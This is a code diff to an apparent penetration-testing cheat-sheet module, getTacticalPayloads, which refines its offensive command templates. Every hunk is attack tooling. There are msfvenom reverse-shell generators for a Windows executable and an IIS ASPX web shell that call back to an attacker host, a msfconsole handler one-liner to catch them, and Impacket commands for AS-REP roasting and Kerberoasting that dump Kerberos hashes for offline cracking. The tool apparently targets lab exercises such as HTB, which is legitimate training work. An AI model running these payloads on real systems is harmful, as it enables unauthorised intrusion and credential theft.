@@ -312,7 +312,7 @@ export function getTacticalPayloads(vars: {
       title: 'Windows x64 Staged Meterpreter EXE',
       os: 'Windows',
       commandTemplate: `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=${lhost} LPORT=${lport} -f exe -o payload.exe`,
-      description: 'Standard Windows 64-bit Meterpreter reverse TCP executable.',
+      description: `Windows 64-bit Meterpreter executable. Meterpreter is staged, so nc cannot catch it: start msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/meterpreter/reverse_tcp; set LHOST ${lhost}; set LPORT ${lport}; run" first.`,
     },
     {
       id: 'msfvenom-windows-aspx',
@@ -320,8 +320,8 @@ export function getTacticalPayloads(vars: {
       subCategory: 'Payloads',
       title: 'IIS ASPX Web Shell (Devel / Windows)',
       os: 'Windows',
-      commandTemplate: `msfvenom -p windows/meterpreter/reverse_tcp LHOST=${lhost} LPORT=${lport} -f aspx -o shell.aspx`,
-      description: 'IIS web shell payload ideal for Microsoft-IIS upload vectors (e.g. HTB Devel).',
+      commandTemplate: `msfvenom -p windows/shell_reverse_tcp LHOST=${lhost} LPORT=${lport} -f aspx -o shell.aspx`,
+      description: 'ASPX reverse shell for uploads to IIS. Stageless x86, so a plain nc listener catches it, and it runs on 32- and 64-bit IIS.',
     },
     {
       id: 'msfvenom-war-tomcat',
@@ -396,7 +396,7 @@ export function getTacticalPayloads(vars: {
       subCategory: 'Kerberos',
       title: 'Impacket GetNPUsers (AS-REP Roasting)',
       os: 'Windows',
-      commandTemplate: `GetNPUsers.py ${domain}/ -usersfile users.txt -format hashcat -outputfile asrep.hashes -dc-ip ${targetIp} -no-pass`,
+      commandTemplate: `impacket-GetNPUsers ${domain}/ -usersfile users.txt -format hashcat -outputfile asrep.hashes -dc-ip ${targetIp} -no-pass`,
       description: 'Query users with DONT_REQ_PREAUTH set to dump decryptable Kerberos ticket hashes.',
     },
     {
@@ -405,7 +405,7 @@ export function getTacticalPayloads(vars: {
       subCategory: 'Kerberos',
       title: 'Impacket GetUserSPNs (Kerberoasting)',
       os: 'Windows',
-      commandTemplate: `GetUserSPNs.py ${domain}/${user}:${password} -dc-ip ${targetIp} -request -outputfile kerberoast.hashes`,
+      commandTemplate: `impacket-GetUserSPNs ${domain}/${user}:'${password}' -dc-ip ${targetIp} -request -outputfile kerberoast.hashes`,
       description: 'Request TGS service tickets for accounts with registered SPNs for offline cracking.',
     },
     {
